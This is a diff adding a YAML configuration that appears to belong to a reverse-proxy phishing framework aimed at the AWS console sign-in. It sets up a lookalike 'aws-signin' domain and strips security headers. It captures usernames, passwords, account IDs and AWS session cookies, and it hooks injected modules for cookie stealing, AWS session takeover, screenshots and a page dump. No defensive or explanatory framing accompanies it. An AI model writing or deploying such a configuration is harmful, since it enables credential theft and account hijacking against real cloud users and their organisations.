@@ -1,0 +1,43 @@
+name: AWS Console
+type: proxy
+
+target:
+  domains:
+    - signin.aws.amazon.com
+    - console.aws.amazon.com
+    - us-east-1.console.aws.amazon.com
+
+proxy:
+  phishing_domain: "aws-signin.{operator_domain}"
+  ssl: auto
+  strip_headers:
+    - content-security-policy
+    - x-frame-options
+    - strict-transport-security
+  inject_point: before_body_close
+
+capture:
+  credentials:
+    - selector: "input[name='username']"
+      label: username
+    - selector: "input[name='password']"
+      label: password
+    - selector: "input[name='account']"
+      label: account_id
+  tokens:
+    - cookie: "aws-creds"
+    - cookie: "aws-userInfo"
+    - cookie: "JSESSIONID"
+    - cookie: "aws-*"
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/cookie_steal
+    - cloud/aws_session
+  delayed_modules:
+    - delay: 30
+      module: spy/screenshot
+  conditional_modules:
+    - condition: "document.querySelector('[data-testid=\"aws-console\"]')"
+      module: recon/dom_dump
